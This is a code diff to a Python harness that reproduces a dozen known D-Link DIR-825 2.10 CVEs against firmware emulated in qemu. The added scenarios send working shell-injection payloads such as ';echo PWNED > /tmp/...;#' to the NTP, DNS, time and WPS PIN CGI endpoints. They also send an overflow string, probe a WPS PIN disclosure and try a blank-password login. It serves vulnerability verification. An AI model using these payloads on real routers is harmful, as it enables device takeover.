@@ -1,11 +1,14 @@
 """Reusable DIR-825 Rev.B 2.10 live scenarios.
 
-The four reviewed CVE paths need two things that the generic HTTP runner does
-not model: a request-triggered follow-up page GET, and a test-harness repair
-for the empty 17-byte client key used by DIR-825's loginList.
+The reviewed paths need two things that the generic single-request runner does
+not model: request-triggered follow-up page GETs, and a test-harness repair
+for the empty 17-byte client key used by DIR-825's loginList.  The registry
+currently covers the 11 local 2.10-relevant CVEs plus CVE-2024-57595
+(described for 2.03 but reproduced on 2.10); one handler can serve two CVE
+scenarios.
 
 This module is deliberately firmware-scoped.  It starts a fresh qemu session
-for every scenario, optionally repairs the key and logs in as admin, then
+for every scenario, optionally repairs the key and logs in, then
 records a small evidence dictionary.  It is a live verification adapter, not
 an exploit framework and not a planner recipe selector by itself.
 """
@@ -107,24 +110,24 @@ def _form(session, path, fields, timeout):
     return session.request(request, timeout=timeout)
 
 
-def _get(session, path, timeout):
+def _get(session, path, timeout, extra_headers=None):
+    headers = {"Host": f"{session.host}:{session.port}",
+               "Connection": "close"}
+    headers.update(extra_headers or {})
     return session.request({
-        "method": "GET", "path": path,
-        "headers": {"Host": f"{session.host}:{session.port}",
-                    "Connection": "close"},
-        "body": "",
+        "method": "GET", "path": path, "headers": headers, "body": "",
     }, timeout=timeout)
 
 
-def _login(session, timeout):
+def _login(session, timeout, username="admin"):
     result = _form(session, "/login.cgi", {
         "html_response_page": "login.asp",
-        "login_name": base64.b64encode(b"admin").decode("ascii"),
+        "login_name": base64.b64encode(username.encode("ascii")).decode("ascii"),
         "login_pass": "", "graph_id": "", "alert_id": "0",
         "graph_code": "", "login": "",
     }, timeout)
     if "index.asp" not in (result.get("resp") or ""):
-        raise RuntimeError("DIR-825 admin login did not reach index.asp")
+        raise RuntimeError(f"DIR-825 {username} login did not reach index.asp")
     return result
 
 
@@ -178,6 +181,103 @@ def _scenario_10213(session, timeout, rootfs):
             "expected": "marker"}
 
 
+def _scenario_9122(session, timeout, rootfs):
+    marker = Path(rootfs) / "tmp" / "dir825_ntp_pwn"
+    try:
+        marker.unlink()
+    except OSError:
+        pass
+    result = _form(session, "/ntp_sync.cgi", {
+        "html_response_page": "index.asp",
+        "ntp_server": ";echo PWNED > /tmp/dir825_ntp_pwn;#",
+    }, timeout)
+    hit = marker.is_file()
+    return {"steps": [result], "status": result.get("status"),
+            "signal": result.get("signal"), "marker_hit": hit,
+            "marker_content": marker.read_text(errors="replace") if hit else "",
+            "expected": "marker"}
+
+
+def _scenario_10214(session, timeout, rootfs):
+    result = _form(session, "/ntp_sync.cgi", {
+        "html_response_page": "index.asp", "ntp_server": "A" * 1500,
+    }, timeout)
+    return {"steps": [result], "status": result.get("status"),
+            "signal": result.get("signal"), "expected": "crash"}
+
+
+def _scenario_10215(session, timeout, rootfs):
+    marker = Path(rootfs) / "tmp" / "dir825_dns_pwn"
+    try:
+        marker.unlink()
+    except OSError:
+        pass
+    result = _form(session, "/dns_query.cgi", {
+        "html_response_page": "index.asp",
+        "dns_query_name": ";echo PWNED > /tmp/dir825_dns_pwn;#",
+    }, timeout)
+    hit = marker.is_file()
+    return {"steps": [result], "status": result.get("status"),
+            "signal": result.get("signal"), "marker_hit": hit,
+            "marker_content": marker.read_text(errors="replace") if hit else "",
+            "expected": "marker"}
+
+
+def _scenario_10216(session, timeout, rootfs):
+    marker = Path(rootfs) / "tmp" / "dir825_time_pwn"
+    try:
+        marker.unlink()
+    except OSError:
+        pass
+    result = _form(session, "/system_time.cgi", {
+        "html_response_page": "index.asp",
+        "date": ";echo PWNED > /tmp/dir825_time_pwn;#",
+    }, timeout)
+    hit = marker.is_file()
+    return {"steps": [result], "status": result.get("status"),
+            "signal": result.get("signal"), "marker_hit": hit,
+            "marker_content": marker.read_text(errors="replace") if hit else "",
+            "expected": "marker"}
+
+
+def _scenario_9126(session, timeout, rootfs):
+    result = _get(session, "/router_info.xml?section=wps", timeout)
+    # resp is deliberately capped at 300 bytes for crash logs; the XML body
+    # lives beyond that in full responses.  Use the multi-recv full payload.
+    body = (result.get("resp_full") or "").partition("\r\n\r\n")[2]
+    pin = "<pin>" in body and "</pin>" in body
+    return {"steps": [result], "status": result.get("status"),
+            "pin_disclosed": pin, "body_len": len(body),
+            "expected": "xml-pin"}
+
+
+def _scenario_9123(session, timeout, rootfs):
+    # run_scenario already performed the blank-password user login.
+    return {"steps": [], "status": "login-success", "expected": "login"}
+
+
+def _scenario_29296(session, timeout, rootfs):
+    result = _get(session, "/vct_wan", timeout)
+    return {"steps": [result], "status": result.get("status"),
+            "signal": result.get("signal"), "expected": "crash"}
+
+
+def _scenario_57595(session, timeout, rootfs):
+    artifact = Path(rootfs) / "x"
+    try:
+        artifact.unlink()
+    except OSError:
+        pass
+    result = _form(session, "/apc_client_pin.cgi", {
+        "html_response_page": "index.asp", "wps_pin": "';ls>x #",
+    }, timeout)
+    hit = artifact.is_file()
+    return {"steps": [result], "status": result.get("status"),
+            "signal": result.get("signal"), "artifact_hit": hit,
+            "artifact_content": artifact.read_text(errors="replace")[:500] if hit else "",
+            "expected": "artifact"}
+
+
 SCENARIOS = {
     "cve-2025-7206": {
         "cve": "CVE-2025-7206", "auth": False, "run": _scenario_7206},
@@ -187,12 +287,36 @@ SCENARIOS = {
         "cve": "CVE-2025-8949", "auth": True, "run": _scenario_8949},
     "cve-2020-10213": {
         "cve": "CVE-2020-10213", "auth": True, "run": _scenario_10213},
+    "cve-2019-9122": {
+        "cve": "CVE-2019-9122", "auth": True, "run": _scenario_9122},
+    "cve-2020-10214": {
+        "cve": "CVE-2020-10214", "auth": True, "run": _scenario_10214},
+    "cve-2020-10215": {
+        "cve": "CVE-2020-10215", "auth": True, "run": _scenario_10215},
+    "cve-2020-10216": {
+        "cve": "CVE-2020-10216", "auth": True, "run": _scenario_10216},
+    "cve-2019-9126": {
+        "cve": "CVE-2019-9126", "auth": False, "run": _scenario_9126},
+    "cve-2019-9123": {
+        "cve": "CVE-2019-9123", "auth": True, "auth_user": "user",
+        "run": _scenario_9123},
+    "cve-2021-29296": {
+        "cve": "CVE-2021-29296", "auth": False, "run": _scenario_29296},
+    "cve-2024-57595": {
+        "cve": "CVE-2024-57595", "auth": True, "run": _scenario_57595},
 }
 
 
 def _pass(name, result):
-    if name == "cve-2020-10213":
+    if name in {"cve-2020-10213", "cve-2019-9122",
+                "cve-2020-10215", "cve-2020-10216"}:
         return result.get("marker_hit") is True
+    if name == "cve-2024-57595":
+        return result.get("artifact_hit") is True
+    if name == "cve-2019-9126":
+        return result.get("pin_disclosed") is True
+    if name == "cve-2019-9123":
+        return result.get("login_success") is True
     return result.get("status") == "crash"
 
 
@@ -207,15 +331,18 @@ def run_scenario(name, *, binary, rootfs, host="192.168.0.1", port=80,
     if not session.start():
         raise RuntimeError(session.error)
     records = []
+    login_ok = False
     try:
         if spec["auth"]:
             records.append(patch_auth_key(session.proc.pid))
-            _login(session, timeout)
+            _login(session, timeout, spec.get("auth_user", "admin"))
+            login_ok = True
         result = spec["run"](session, timeout, rootfs)
     finally:
         session.stop()
     result["scenario"] = name
     result["cve"] = spec["cve"]
+    result["login_success"] = login_ok
     result["passed"] = _pass(name, result)
     result["auth_harness"] = records
     return result
@@ -223,7 +350,7 @@ def run_scenario(name, *, binary, rootfs, host="192.168.0.1", port=80,
 
 def run_all(*, binary, rootfs, host="192.168.0.1", port=80,
             timeout=8.0, log=print):
-    """Run all four reviewed scenarios, each with a fresh service process."""
+    """Run all reviewed DIR-825 scenarios, each with a fresh service process."""
     results = {}
     for name in SCENARIOS:
         log(f"[dir825-scenario] {name}")
